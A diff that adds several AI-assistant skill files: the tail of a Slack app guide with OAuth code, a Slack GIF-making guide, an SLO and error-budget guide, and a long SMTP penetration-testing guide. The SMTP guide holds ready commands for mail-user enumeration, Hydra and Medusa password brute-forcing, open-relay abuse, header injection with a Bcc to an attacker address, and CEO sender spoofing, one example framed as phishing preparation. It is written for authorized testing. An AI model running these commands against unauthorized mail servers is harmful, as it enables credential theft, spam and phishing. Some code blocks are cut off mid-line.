+                    "text": f"*Service:*\n{incident['service']}"
+                },
+                {
+                    "type": "mrkdwn",
+                    "text": f"*Reported:*\n<!date^{incident['timestamp']}^{date_short} {time}|{incident['timestamp']}>"
+                }
+            ]
+        },
+        # Description
+        {
+            "type": "section",
+            "text": {
+                "type": "mrkdwn",
+                "text": f"*Description:*\n{incident['description'][:2000]}"
+            }
+        },
+        # Divider
+        {"type": "divider"},
+        # Action buttons
+        {
+            "type": "actions",
+            "block_id": f"incident_actions_{incident['id']}",
+            "elements": [
+                {
+                    "type": "button",
+                    "text": {"type": "plain_text", "text": "Acknowledge"},
+                    "style": "primary",
+                    "action_id": "acknowle
+```
+
+### OAuth Installation Pattern
+
+Enable users to install your app in their workspaces via OAuth 2.0.
+Bolt handles most of the OAuth flow, but you need to configure it
+and store tokens securely.
+
+Key OAuth concepts:
+- Scopes define permissions (request minimum needed)
+- Tokens are workspace-specific
+- Installation data must be stored persistently
+- Users can add scopes later (additive)
+
+70% of users abandon installation when confronted with excessive
+permission requests - request only what you need!
+
+
+**When to use**: ['Distributing app to multiple workspaces', 'Building public Slack apps', 'Enterprise-grade integrations']
+
+```python
+from slack_bolt import App
+from slack_bolt.oauth.oauth_settings import OAuthSettings
+from slack_sdk.oauth.installation_store import FileInstallationStore
+from slack_sdk.oauth.state_store import FileOAuthStateStore
+import os
+
+# For production, use database-backed stores
+# For example: PostgreSQL, MongoDB, Redis
+
+class DatabaseInstallationStore:
+    """Store installation data in your database."""
+
+    async def save(self, installation):
+        """Save installation when user completes OAuth."""
+        await db.installations.upsert({
+            "team_id": installation.team_id,
+            "enterprise_id": installation.enterprise_id,
+            "bot_token": encrypt(installation.bot_token),
+            "bot_user_id": installation.bot_user_id,
+            "bot_scopes": installation.bot_scopes,
+            "user_id": installation.user_id,
+            "installed_at": installation.installed_at
+        })
+
+    async def find_installation(self, *, enterprise_id, team_id, user_id=None, is_enterprise_install=False):
+        """Find installation for a workspace."""
+        record = await db.installations.find_one({
+            "team_id": team_id,
+            "enterprise_id": enterprise_id
+        })
+
+        if record:
+            return Installation(
+                bot_token=decrypt(record["bot_token"]),
+                # ... other fields
+            )
+        return None
+
+# Initialize OAuth-enabled app
+app = App(
+    signing_secret=os.environ["SLACK_SIGNING_SECRET"],
+    oauth_settings=OAuthSettings(
+        client_id=os.environ["SLACK_CLIENT_ID"],
+        client_secret=os.environ["SLACK_CLIENT_SECRET"],
+        scopes=[
+            "channels:history",
+            "channels:read",
+            "chat:write",
+            "commands",
+            "users:read"
+        ],
+        user_scopes=[],  # User token scopes if needed
+        installation_store=DatabaseInstallationStore(),
+        state_store=FileOAuthStateStore(expiration_seconds=600)
+    )
+)
+
+# OAuth routes are handled a
+```
+
+## ⚠️ Sharp Edges
+
+| Issue | Severity | Solution |
+|-------|----------|----------|
+| Issue | critical | ## Acknowledge immediately, process later |
+| Issue | critical | ## Proper state validation |
+| Issue | critical | ## Never hardcode or log tokens |
+| Issue | high | ## Request minimum required scopes |
+| Issue | medium | ## Know and respect the limits |
+| Issue | high | ## Socket Mode: Only for development |
+| Issue | critical | ## Bolt handles this automatically |
+
+
+
+# Skill: slack-gif-creator
+
+---
+name: slack-gif-creator
+description: Knowledge and utilities for creating animated GIFs optimized for Slack. Provides constraints, validation tools, and animation concepts. Use when users request animated GIFs for Slack like "make me a GIF of X doing Y for Slack."
+license: Complete terms in LICENSE.txt
+---
+
+# Slack GIF Creator
+
+A toolkit providing utilities and knowledge for creating animated GIFs optimized for Slack.
+
+## Slack Requirements
+
+**Dimensions:**
+- Emoji GIFs: 128x128 (recommended)
+- Message GIFs: 480x480
+
+**Parameters:**
+- FPS: 10-30 (lower is smaller file size)
+- Colors: 48-128 (fewer = smaller file size)
+- Duration: Keep under 3 seconds for emoji GIFs
+
+## Core Workflow
+
+```python
+from core.gif_builder import GIFBuilder
+from PIL import Image, ImageDraw
+
+# 1. Create builder
+builder = GIFBuilder(width=128, height=128, fps=10)
+
+# 2. Generate frames
+for i in range(12):
+    frame = Image.new('RGB', (128, 128), (240, 248, 255))
+    draw = ImageDraw.Draw(frame)
+
+    # Draw your animation using PIL primitives
+    # (circles, polygons, lines, etc.)
+
+    builder.add_frame(frame)
+
+# 3. Save with optimization
+builder.save('output.gif', num_colors=48, optimize_for_emoji=True)
+```
+
+## Drawing Graphics
+
+### Working with User-Uploaded Images
+If a user uploads an image, consider whether they want to:
+- **Use it directly** (e.g., "animate this", "split this into frames")
+- **Use it as inspiration** (e.g., "make something like this")
+
+Load and work with images using PIL:
+```python
+from PIL import Image
+
+uploaded = Image.open('file.png')
+# Use directly, or just as reference for colors/style
+```
+
+### Drawing from Scratch
+When drawing graphics from scratch, use PIL ImageDraw primitives:
+
+```python
+from PIL import ImageDraw
+
+draw = ImageDraw.Draw(frame)
+
+# Circles/ovals
+draw.ellipse([x1, y1, x2, y2], fill=(r, g, b), outline=(r, g, b), width=3)
+
+# Stars, triangles, any polygon
+points = [(x1, y1), (x2, y2), (x3, y3), ...]
+draw.polygon(points, fill=(r, g, b), outline=(r, g, b), width=3)
+
+# Lines
+draw.line([(x1, y1), (x2, y2)], fill=(r, g, b), width=5)
+
+# Rectangles
+draw.rectangle([x1, y1, x2, y2], fill=(r, g, b), outline=(r, g, b), width=3)
+```
+
+**Don't use:** Emoji fonts (unreliable across platforms) or assume pre-packaged graphics exist in this skill.
+
+### Making Graphics Look Good
+
+Graphics should look polished and creative, not basic. Here's how:
+
+**Use thicker lines** - Always set `width=2` or higher for outlines and lines. Thin lines (width=1) look choppy and amateurish.
+
+**Add visual depth**:
+- Use gradients for backgrounds (`create_gradient_background`)
+- Layer multiple shapes for complexity (e.g., a star with a smaller star inside)
+
+**Make shapes more interesting**:
+- Don't just draw a plain circle - add highlights, rings, or patterns
+- Stars can have glows (draw larger, semi-transparent versions behind)
+- Combine multiple shapes (stars + sparkles, circles + rings)
+
+**Pay attention to colors**:
+- Use vibrant, complementary colors
+- Add contrast (dark outlines on light shapes, light outlines on dark shapes)
+- Consider the overall composition
+
+**For complex shapes** (hearts, snowflakes, etc.):
+- Use combinations of polygons and ellipses
+- Calculate points carefully for symmetry
+- Add details (a heart can have a highlight curve, snowflakes have intricate branches)
+
+Be creative and detailed! A good Slack GIF should look polished, not like placeholder graphics.
+
+## Available Utilities
+
+### GIFBuilder (`core.gif_builder`)
+Assembles frames and optimizes for Slack:
+```python
+builder = GIFBuilder(width=128, height=128, fps=10)
+builder.add_frame(frame)  # Add PIL Image
+builder.add_frames(frames)  # Add list of frames
+builder.save('out.gif', num_colors=48, optimize_for_emoji=True, remove_duplicates=True)
+```
+
+### Validators (`core.validators`)
+Check if GIF meets Slack requirements:
+```python
+from core.validators import validate_gif, is_slack_ready
+
+# Detailed validation
+passes, info = validate_gif('my.gif', is_emoji=True, verbose=True)
+
+# Quick check
+if is_slack_ready('my.gif'):
+    print("Ready!")
+```
+
+### Easing Functions (`core.easing`)
+Smooth motion instead of linear:
+```python
+from core.easing import interpolate
+
+# Progress from 0.0 to 1.0
+t = i / (num_frames - 1)
+
+# Apply easing
+y = interpolate(start=0, end=400, t=t, easing='ease_out')
+
+# Available: linear, ease_in, ease_out, ease_in_out,
+#           bounce_out, elastic_out, back_out
+```
+
+### Frame Helpers (`core.frame_composer`)
+Convenience functions for common needs:
+```python
+from core.frame_composer import (
+    create_blank_frame,         # Solid color background
+    create_gradient_background,  # Vertical gradient
+    draw_circle,                # Helper for circles
+    draw_text,                  # Simple text rendering
+    draw_star                   # 5-pointed star
+)
+```
+
+## Animation Concepts
+
+### Shake/Vibrate
+Offset object position with oscillation:
+- Use `math.sin()` or `math.cos()` with frame index
+- Add small random variations for natural feel
+- Apply to x and/or y position
+
+### Pulse/Heartbeat
+Scale object size rhythmically:
+- Use `math.sin(t * frequency * 2 * math.pi)` for smooth pulse
+- For heartbeat: two quick pulses then pause (adjust sine wave)
+- Scale between 0.8 and 1.2 of base size
+
+### Bounce
+Object falls and bounces:
+- Use `interpolate()` with `easing='bounce_out'` for landing
+- Use `easing='ease_in'` for falling (accelerating)
+- Apply gravity by increasing y velocity each frame
+
+### Spin/Rotate
+Rotate object around center:
+- PIL: `image.rotate(angle, resample=Image.BICUBIC)`
+- For wobble: use sine wave for angle instead of linear
+
+### Fade In/Out
+Gradually appear or disappear:
+- Create RGBA image, adjust alpha channel
+- Or use `Image.blend(image1, image2, alpha)`
+- Fade in: alpha from 0 to 1
+- Fade out: alpha from 1 to 0
+
+### Slide
+Move object from off-screen to position:
+- Start position: outside frame bounds
+- End position: target location
+- Use `interpolate()` with `easing='ease_out'` for smooth stop
+- For overshoot: use `easing='back_out'`
+
+### Zoom
+Scale and position for zoom effect:
+- Zoom in: scale from 0.1 to 2.0, crop center
+- Zoom out: scale from 2.0 to 1.0
+- Can add motion blur for drama (PIL filter)
+
+### Explode/Particle Burst
+Create particles radiating outward:
+- Generate particles with random angles and velocities
+- Update each particle: `x += vx`, `y += vy`
+- Add gravity: `vy += gravity_constant`
+- Fade out particles over time (reduce alpha)
+
+## Optimization Strategies
+
+Only when asked to make the file size smaller, implement a few of the following methods:
+
+1. **Fewer frames** - Lower FPS (10 instead of 20) or shorter duration
+2. **Fewer colors** - `num_colors=48` instead of 128
+3. **Smaller dimensions** - 128x128 instead of 480x480
+4. **Remove duplicates** - `remove_duplicates=True` in save()
+5. **Emoji mode** - `optimize_for_emoji=True` auto-optimizes
+
+```python
+# Maximum optimization for emoji
+builder.save(
+    'emoji.gif',
+    num_colors=48,
+    optimize_for_emoji=True,
+    remove_duplicates=True
+)
+```
+
+## Philosophy
+
+This skill provides:
+- **Knowledge**: Slack's requirements and animation concepts
+- **Utilities**: GIFBuilder, validators, easing functions
+- **Flexibility**: Create the animation logic using PIL primitives
+
+It does NOT provide:
+- Rigid animation templates or pre-made functions
+- Emoji font rendering (unreliable across platforms)
+- A library of pre-packaged graphics built into the skill
+
+**Note on user uploads**: This skill doesn't include pre-built graphics, but if a user uploads an image, use PIL to load and work with it - interpret based on their request whether they want it used directly or just as inspiration.
+
+Be creative! Combine concepts (bouncing + rotating, pulsing + sliding, etc.) and use PIL's full capabilities.
+
+## Dependencies
+
+```bash
+pip install pillow imageio numpy
+```
+
+
+
+# Skill: slo-implementation
+
+---
+name: slo-implementation
+description: Define and implement Service Level Indicators (SLIs) and Service Level Objectives (SLOs) with error budgets and alerting. Use when establishing reliability targets, implementing SRE practices, or measuring service performance.
+---
+
+# SLO Implementation
+
+Framework for defining and implementing Service Level Indicators (SLIs), Service Level Objectives (SLOs), and error budgets.
+
+## Do not use this skill when
+
+- The task is unrelated to slo implementation
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Purpose
+
+Implement measurable reliability targets using SLIs, SLOs, and error budgets to balance reliability with innovation velocity.
+
+## Use this skill when
+
+- Define service reliability targets
+- Measure user-perceived reliability
+- Implement error budgets
+- Create SLO-based alerts
+- Track reliability goals
+
+## SLI/SLO/SLA Hierarchy
+
+```
+SLA (Service Level Agreement)
+  ↓ Contract with customers
+SLO (Service Level Objective)
+  ↓ Internal reliability target
+SLI (Service Level Indicator)
+  ↓ Actual measurement
+```
+
+## Defining SLIs
+
+### Common SLI Types
+
+#### 1. Availability SLI
+```promql
+# Successful requests / Total requests
+sum(rate(http_requests_total{status!~"5.."}[28d]))
+/
+sum(rate(http_requests_total[28d]))
+```
+
+#### 2. Latency SLI
+```promql
+# Requests below latency threshold / Total requests
+sum(rate(http_request_duration_seconds_bucket{le="0.5"}[28d]))
+/
+sum(rate(http_request_duration_seconds_count[28d]))
+```
+
+#### 3. Durability SLI
+```
+# Successful writes / Total writes
+sum(storage_writes_successful_total)
+/
+sum(storage_writes_total)
+```
+
+**Reference:** See `references/slo-definitions.md`
+
+## Setting SLO Targets
+
+### Availability SLO Examples
+
+| SLO % | Downtime/Month | Downtime/Year |
+|-------|----------------|---------------|
+| 99%   | 7.2 hours      | 3.65 days     |
+| 99.9% | 43.2 minutes   | 8.76 hours    |
+| 99.95%| 21.6 minutes   | 4.38 hours    |
+| 99.99%| 4.32 minutes   | 52.56 minutes |
+
+### Choose Appropriate SLOs
+
+**Consider:**
+- User expectations
+- Business requirements
+- Current performance
+- Cost of reliability
+- Competitor benchmarks
+
+**Example SLOs:**
+```yaml
+slos:
+  - name: api_availability
+    target: 99.9
+    window: 28d
+    sli: |
+      sum(rate(http_requests_total{status!~"5.."}[28d]))
+      /
+      sum(rate(http_requests_total[28d]))
+
+  - name: api_latency_p95
+    target: 99
+    window: 28d
+    sli: |
+      sum(rate(http_request_duration_seconds_bucket{le="0.5"}[28d]))
+      /
+      sum(rate(http_request_duration_seconds_count[28d]))
+```
+
+## Error Budget Calculation
+
+### Error Budget Formula
+
+```
+Error Budget = 1 - SLO Target
+```
+
+**Example:**
+- SLO: 99.9% availability
+- Error Budget: 0.1% = 43.2 minutes/month
+- Current Error: 0.05% = 21.6 minutes/month
+- Remaining Budget: 50%
+
+### Error Budget Policy
+
+```yaml
+error_budget_policy:
+  - remaining_budget: 100%
+    action: Normal development velocity
+  - remaining_budget: 50%
+    action: Consider postponing risky changes
+  - remaining_budget: 10%
+    action: Freeze non-critical changes
+  - remaining_budget: 0%
+    action: Feature freeze, focus on reliability
+```
+
+**Reference:** See `references/error-budget.md`
+
+## SLO Implementation
+
+### Prometheus Recording Rules
+
+```yaml
+# SLI Recording Rules
+groups:
+  - name: sli_rules
+    interval: 30s
+    rules:
+      # Availability SLI
+      - record: sli:http_availability:ratio
+        expr: |
+          sum(rate(http_requests_total{status!~"5.."}[28d]))
+          /
+          sum(rate(http_requests_total[28d]))
+
+      # Latency SLI (requests < 500ms)
+      - record: sli:http_latency:ratio
+        expr: |
+          sum(rate(http_request_duration_seconds_bucket{le="0.5"}[28d]))
+          /
+          sum(rate(http_request_duration_seconds_count[28d]))
+
+  - name: slo_rules
+    interval: 5m
+    rules:
+      # SLO compliance (1 = meeting SLO, 0 = violating)
+      - record: slo:http_availability:compliance
+        expr: sli:http_availability:ratio >= bool 0.999
+
+      - record: slo:http_latency:compliance
+        expr: sli:http_latency:ratio >= bool 0.99
+
+      # Error budget remaining (percentage)
+      - record: slo:http_availability:error_budget_remaining
+        expr: |
+          (sli:http_availability:ratio - 0.999) / (1 - 0.999) * 100
+
+      # Error budget burn rate
+      - record: slo:http_availability:burn_rate_5m
+        expr: |
+          (1 - (
+            sum(rate(http_requests_total{status!~"5.."}[5m]))
+            /
+            sum(rate(http_requests_total[5m]))
+          )) / (1 - 0.999)
+```
+
+### SLO Alerting Rules
+
+```yaml
+groups:
+  - name: slo_alerts
+    interval: 1m
+    rules:
+      # Fast burn: 14.4x rate, 1 hour window
+      # Consumes 2% error budget in 1 hour
+      - alert: SLOErrorBudgetBurnFast
+        expr: |
+          slo:http_availability:burn_rate_1h > 14.4
+          and
+          slo:http_availability:burn_rate_5m > 14.4
+        for: 2m
+        labels:
+          severity: critical
+        annotations:
+          summary: "Fast error budget burn detected"
+          description: "Error budget burning at {{ $value }}x rate"
+
+      # Slow burn: 6x rate, 6 hour window
+      # Consumes 5% error budget in 6 hours
+      - alert: SLOErrorBudgetBurnSlow
+        expr: |
+          slo:http_availability:burn_rate_6h > 6
+          and
+          slo:http_availability:burn_rate_30m > 6
+        for: 15m
+        labels:
+          severity: warning
+        annotations:
+          summary: "Slow error budget burn detected"
+          description: "Error budget burning at {{ $value }}x rate"
+
+      # Error budget exhausted
+      - alert: SLOErrorBudgetExhausted
+        expr: slo:http_availability:error_budget_remaining < 0
+        for: 5m
+        labels:
+          severity: critical
+        annotations:
+          summary: "SLO error budget exhausted"
+          description: "Error budget remaining: {{ $value }}%"
+```
+
+## SLO Dashboard
+
+**Grafana Dashboard Structure:**
+
+```
+┌────────────────────────────────────┐
+│ SLO Compliance (Current)           │
+│ ✓ 99.95% (Target: 99.9%)          │
+├────────────────────────────────────┤
+│ Error Budget Remaining: 65%        │
+│ ████████░░ 65%                     │
+├────────────────────────────────────┤
+│ SLI Trend (28 days)                │
+│ [Time series graph]                │
+├────────────────────────────────────┤
+│ Burn Rate Analysis                 │
+│ [Burn rate by time window]         │
+└────────────────────────────────────┘
+```
+
+**Example Queries:**
+
+```promql
+# Current SLO compliance
+sli:http_availability:ratio * 100
+
+# Error budget remaining
+slo:http_availability:error_budget_remaining
+
+# Days until error budget exhausted (at current burn rate)
+(slo:http_availability:error_budget_remaining / 100)
+*
+28
+/
+(1 - sli:http_availability:ratio) * (1 - 0.999)
+```
+
+## Multi-Window Burn Rate Alerts
+
+```yaml
+# Combination of short and long windows reduces false positives
+rules:
+  - alert: SLOBurnRateHigh
+    expr: |
+      (
+        slo:http_availability:burn_rate_1h > 14.4
+        and
+        slo:http_availability:burn_rate_5m > 14.4
+      )
+      or
+      (
+        slo:http_availability:burn_rate_6h > 6
+        and
+        slo:http_availability:burn_rate_30m > 6
+      )
+    labels:
+      severity: critical
+```
+
+## SLO Review Process
+
+### Weekly Review
+- Current SLO compliance
+- Error budget status
+- Trend analysis
+- Incident impact
+
+### Monthly Review
+- SLO achievement
+- Error budget usage
+- Incident postmortems
+- SLO adjustments
+
+### Quarterly Review
+- SLO relevance
+- Target adjustments
+- Process improvements
+- Tooling enhancements
+
+## Best Practices
+
+1. **Start with user-facing services**
+2. **Use multiple SLIs** (availability, latency, etc.)
+3. **Set achievable SLOs** (don't aim for 100%)
+4. **Implement multi-window alerts** to reduce noise
+5. **Track error budget** consistently
+6. **Review SLOs regularly**
+7. **Document SLO decisions**
+8. **Align with business goals**
+9. **Automate SLO reporting**
+10. **Use SLOs for prioritization**
+
+## Reference Files
+
+- `assets/slo-template.md` - SLO definition template
+- `references/slo-definitions.md` - SLO definition patterns
+- `references/error-budget.md` - Error budget calculations
+
+## Related Skills
+
+- `prometheus-configuration` - For metric collection
+- `grafana-dashboards` - For SLO visualization
+
+
+
+# Skill: smtp-penetration-testing
+
+---
+name: SMTP Penetration Testing
+description: This skill should be used when the user asks to "perform SMTP penetration testing", "enumerate email users", "test for open mail relays", "grab SMTP banners", "brute force email credentials", or "assess mail server security". It provides comprehensive techniques for testing SMTP server security.
+metadata:
+  author: zebbern
+  version: "1.1"
+---
+
+# SMTP Penetration Testing
+
+## Purpose
+
+Conduct comprehensive security assessments of SMTP (Simple Mail Transfer Protocol) servers to identify vulnerabilities including open relays, user enumeration, weak authentication, and misconfiguration. This skill covers banner grabbing, user enumeration techniques, relay testing, brute force attacks, and security hardening recommendations.
+
+## Prerequisites
+
+### Required Tools
+```bash
+# Nmap with SMTP scripts
+sudo apt-get install nmap
+
+# Netcat
+sudo apt-get install netcat
+
+# Hydra for brute force
+sudo apt-get install hydra
+
+# SMTP user enumeration tool
+sudo apt-get install smtp-user-enum
+
+# Metasploit Framework
+msfconsole
+```
+
+### Required Knowledge
+- SMTP protocol fundamentals
+- Email architecture (MTA, MDA, MUA)
+- DNS and MX records
+- Network protocols
+
+### Required Access
+- Target SMTP server IP/hostname
+- Written authorization for testing
+- Wordlists for enumeration and brute force
+
+## Outputs and Deliverables
+
+1. **SMTP Security Assessment Report** - Comprehensive vulnerability findings
+2. **User Enumeration Results** - Valid email addresses discovered
+3. **Relay Test Results** - Open relay status and exploitation potential
+4. **Remediation Recommendations** - Security hardening guidance
+
+## Core Workflow
+
+### Phase 1: SMTP Architecture Understanding
+
+```
+Components: MTA (transfer) → MDA (delivery) → MUA (client)
+
+Ports: 25 (SMTP), 465 (SMTPS), 587 (submission), 2525 (alternative)
+
+Workflow: Sender MUA → Sender MTA → DNS/MX → Recipient MTA → MDA → Recipient MUA
+```
+
+### Phase 2: SMTP Service Discovery
+
+Identify SMTP servers and versions:
+
+```bash
+# Discover SMTP ports
+nmap -p 25,465,587,2525 -sV TARGET_IP
+
+# Aggressive service detection
+nmap -sV -sC -p 25 TARGET_IP
+
+# SMTP-specific scripts
+nmap --script=smtp-* -p 25 TARGET_IP
+
+# Discover MX records for domain
+dig MX target.com
+nslookup -type=mx target.com
+host -t mx target.com
+```
+
+### Phase 3: Banner Grabbing
+
+Retrieve SMTP server information:
+
+```bash
+# Using Telnet
+telnet TARGET_IP 25
+# Response: 220 mail.target.com ESMTP Postfix
+
+# Using Netcat
+nc TARGET_IP 25
+# Response: 220 mail.target.com ESMTP
+
+# Using Nmap
+nmap -sV -p 25 TARGET_IP
+# Version detection extracts banner info
+
+# Manual SMTP commands
+EHLO test
+# Response reveals supported extensions
+```
+
+Parse banner information:
+
+```
+Banner reveals:
+- Server software (Postfix, Sendmail, Exchange)
+- Version information
+- Hostname
+- Supported SMTP extensions (STARTTLS, AUTH, etc.)
+```
+
+### Phase 4: SMTP Command Enumeration
+
+Test available SMTP commands:
+
+```bash
+# Connect and test commands
+nc TARGET_IP 25
+
+# Initial greeting
+EHLO attacker.com
+
+# Response shows capabilities:
+250-mail.target.com
+250-PIPELINING
+250-SIZE 10240000
+250-VRFY
+250-ETRN
+250-STARTTLS
+250-AUTH PLAIN LOGIN
+250-8BITMIME
+250 DSN
+```
+
+Key commands to test:
+
+```bash
+# VRFY - Verify user exists
+VRFY admin
+250 2.1.5 admin@target.com
+
+# EXPN - Expand mailing list
+EXPN staff
+250 2.1.5 user1@target.com
+250 2.1.5 user2@target.com
+
+# RCPT TO - Recipient verification
+MAIL FROM:<test@attacker.com>
+RCPT TO:<admin@target.com>
+# 250 OK = user exists
+# 550 = user doesn't exist
+```
+
+### Phase 5: User Enumeration
+
+Enumerate valid email addresses:
+
+```bash
+# Using smtp-user-enum with VRFY
+smtp-user-enum -M VRFY -U /usr/share/wordlists/users.txt -t TARGET_IP
+
+# Using EXPN method
+smtp-user-enum -M EXPN -U /usr/share/wordlists/users.txt -t TARGET_IP
+
+# Using RCPT method
+smtp-user-enum -M RCPT -U /usr/share/wordlists/users.txt -t TARGET_IP
+
+# Specify port and domain
+smtp-user-enum -M VRFY -U users.txt -t TARGET_IP -p 25 -d target.com
+```
+
+Using Metasploit:
+
+```bash
+use auxiliary/scanner/smtp/smtp_enum
+set RHOSTS TARGET_IP
+set USER_FILE /usr/share/wordlists/metasploit/unix_users.txt
+set UNIXONLY true
+run
+```
+
+Using Nmap:
+
+```bash
+# SMTP user enumeration script
+nmap --script smtp-enum-users -p 25 TARGET_IP
+
+# With custom user list
+nmap --script smtp-enum-users --script-args smtp-enum-users.methods={VRFY,EXPN,RCPT} -p 25 TARGET_IP
+```
+
+### Phase 6: Open Relay Testing
+
+Test for unauthorized email relay:
+
+```bash
+# Using Nmap
+nmap -p 25 --script smtp-open-relay TARGET_IP
+
+# Manual testing via Telnet
+telnet TARGET_IP 25
+HELO attacker.com
+MAIL FROM:<test@attacker.com>
+RCPT TO:<victim@external-domain.com>
+DATA
+Subject: Relay Test
+This is a test.
+.
+QUIT
+
+# If accepted (250 OK), server is open relay
+```
+
+Using Metasploit:
+
+```bash
+use auxiliary/scanner/smtp/smtp_relay
+set RHOSTS TARGET_IP
+run
+```
+
+Test variations:
+
+```bash
+# Test different sender/recipient combinations
+MAIL FROM:<>
+MAIL FROM:<test@[attacker_IP]>
+MAIL FROM:<test@target.com>
+
+RCPT TO:<test@external.com>
+RCPT TO:<"test@external.com">
+RCPT TO:<test%external.com@target.com>
+```
+
+### Phase 7: Brute Force Authentication
+
+Test for weak SMTP credentials:
+
+```bash
+# Using Hydra
+hydra -l admin -P /usr/share/wordlists/rockyou.txt smtp://TARGET_IP
+
+# With specific port and SSL
+hydra -l admin -P passwords.txt -s 465 -S TARGET_IP smtp
+
+# Multiple users
+hydra -L users.txt -P passwords.txt TARGET_IP smtp
+
+# Verbose output
+hydra -l admin -P passwords.txt smtp://TARGET_IP -V
+```
+
+Using Medusa:
+
+```bash
+medusa -h TARGET_IP -u admin -P /path/to/passwords.txt -M smtp
+```
+
+Using Metasploit:
+
+```bash
+use auxiliary/scanner/smtp/smtp_login
+set RHOSTS TARGET_IP
+set USER_FILE /path/to/users.txt
+set PASS_FILE /path/to/passwords.txt
+set VERBOSE true
+run
+```
+
+### Phase 8: SMTP Command Injection
+
+Test for command injection vulnerabilities:
+
+```bash
+# Header injection test
+MAIL FROM:<attacker@test.com>
+RCPT TO:<victim@target.com>
+DATA
+Subject: Test
+Bcc: hidden@attacker.com
+X-Injected: malicious-header
+
+Injected content
+.
+```
+
+Email spoofing test:
+
+```bash
+# Spoofed sender (tests SPF/DKIM protection)
+MAIL FROM:<ceo@target.com>
+RCPT TO:<employee@target.com>
+DATA
+From: CEO <ceo@target.com>
+Subject: Urgent Request
+Please process this request immediately.
+.
+```
+
+### Phase 9: TLS/SSL Security Testing
+
+Test encryption configuration:
+
+```bash
+# STARTTLS support check
+openssl s_client -connect TARGET_IP:25 -starttls smtp
+
+# Direct SSL (port 465)
+openssl s_client -connect TARGET_IP:465
+
+# Cipher enumeration
+nmap --script ssl-enum-ciphers -p 25 TARGET_IP
+```
+
+### Phase 10: SPF, DKIM, DMARC Analysis
+
+Check email authentication records:
+
+```bash
+# SPF/DKIM/DMARC record lookups
+dig TXT target.com | grep spf            # SPF
+dig TXT selector._domainkey.target.com    # DKIM
+dig TXT _dmarc.target.com                 # DMARC
+
+# SPF policy: -all = strict fail, ~all = soft fail, ?all = neutral
+```
+
+## Quick Reference
+
+### Essential SMTP Commands
+
+| Command | Purpose | Example |
+|---------|---------|---------|
+| HELO | Identify client | `HELO client.com` |
+| EHLO | Extended HELO | `EHLO client.com` |
+| MAIL FROM | Set sender | `MAIL FROM:<sender@test.com>` |
+| RCPT TO | Set recipient | `RCPT TO:<user@target.com>` |
+| DATA | Start message body | `DATA` |
+| VRFY | Verify user | `VRFY admin` |
+| EXPN | Expand alias | `EXPN staff` |
+| QUIT | End session | `QUIT` |
+
+### SMTP Response Codes
+
+| Code | Meaning |
+|------|---------|
+| 220 | Service ready |
+| 221 | Closing connection |
+| 250 | OK / Requested action completed |
+| 354 | Start mail input |
+| 421 | Service not available |
+| 450 | Mailbox unavailable |
+| 550 | User unknown / Mailbox not found |
+| 553 | Mailbox name not allowed |
+
+### Enumeration Tool Commands
+
+| Tool | Command |
+|------|---------|
+| smtp-user-enum | `smtp-user-enum -M VRFY -U users.txt -t IP` |
+| Nmap | `nmap --script smtp-enum-users -p 25 IP` |
+| Metasploit | `use auxiliary/scanner/smtp/smtp_enum` |
+| Netcat | `nc IP 25` then manual commands |
+
+### Common Vulnerabilities
+
+| Vulnerability | Risk | Test Method |
+|--------------|------|-------------|
+| Open Relay | High | Relay test with external recipient |
+| User Enumeration | Medium | VRFY/EXPN/RCPT commands |
+| Banner Disclosure | Low | Banner grabbing |
+| Weak Auth | High | Brute force attack |
+| No TLS | Medium | STARTTLS test |
+| Missing SPF/DKIM | Medium | DNS record lookup |
+
+## Constraints and Limitations
+
+### Legal Requirements
+- Only test SMTP servers you own or have authorization to test
+- Sending spam or malicious emails is illegal
+- Document all testing activities
+- Do not abuse discovered open relays
+
+### Technical Limitations
+- VRFY/EXPN often disabled on modern servers
+- Rate limiting may slow enumeration
+- Some servers respond identically for valid/invalid users
+- Greylisting may delay enumeration responses
+
+### Ethical Boundaries
+- Never send actual spam through discovered relays
+- Do not harvest email addresses for malicious use
+- Report open relays to server administrators
+- Use findings only for authorized security improvement
+
+## Examples
+
+### Example 1: Complete SMTP Assessment
+
+**Scenario:** Full security assessment of mail server
+
+```bash
+# Step 1: Service discovery
+nmap -sV -sC -p 25,465,587 mail.target.com
+
+# Step 2: Banner grab
+nc mail.target.com 25
+EHLO test.com
+QUIT
+
+# Step 3: User enumeration
+smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/top-usernames-shortlist.txt -t mail.target.com
+
+# Step 4: Open relay test
+nmap -p 25 --script smtp-open-relay mail.target.com
+
+# Step 5: Authentication test
+hydra -l admin -P /usr/share/wordlists/fasttrack.txt smtp://mail.target.com
+
+# Step 6: TLS check
+openssl s_client -connect mail.target.com:25 -starttls smtp
+
+# Step 7: Check email authentication
+dig TXT target.com | grep spf
+dig TXT _dmarc.target.com
+```
+
+### Example 2: User Enumeration Attack
+
+**Scenario:** Enumerate valid users for phishing preparation
+
+```bash
+# Method 1: VRFY
+smtp-user-enum -M VRFY -U users.txt -t 192.168.1.100 -p 25
+
+# Method 2: RCPT with timing analysis
+smtp-user-enum -M RCPT -U users.txt -t 192.168.1.100 -p 25 -d target.com
+
+# Method 3: Metasploit
+msfconsole
+use auxiliary/scanner/smtp/smtp_enum
+set RHOSTS 192.168.1.100
+set USER_FILE /usr/share/metasploit-framework/data/wordlists/unix_users.txt
+run
+
+# Results show valid users
+[+] 192.168.1.100:25 - Found user: admin
+[+] 192.168.1.100:25 - Found user: root
+[+] 192.168.1.100:25 - Found user: postmaster
+```
+
+### Example 3: Open Relay Exploitation
+
+**Scenario:** Test and document open relay vulnerability
+
+```bash
+# Test via Telnet
+telnet mail.target.com 25
+HELO attacker.com
+MAIL FROM:<test@attacker.com>
+RCPT TO:<test@gmail.com>
+# If 250 OK - VULNERABLE
+
+# Document with Nmap
+nmap -p 25 --script smtp-open-relay --script-args smtp-open-relay.from=test@attacker.com,smtp-open-relay.to=test@external.com mail.target.com
+
+# Output:
+# PORT   STATE SERVICE
+# 25/tcp open  smtp
+# |_smtp-open-relay: Server is an open relay (14/16 tests)
+```
+
+## Troubleshooting
+
+| Issue | Cause | Solution |
+|-------|-------|----------|
+| Connection Refused | Port blocked or closed | Check port with nmap; ISP may block port 25; try 587/465; use VPN |
+| VRFY/EXPN Disabled | Server hardened | Use RCPT TO method; analyze response time/code variations |
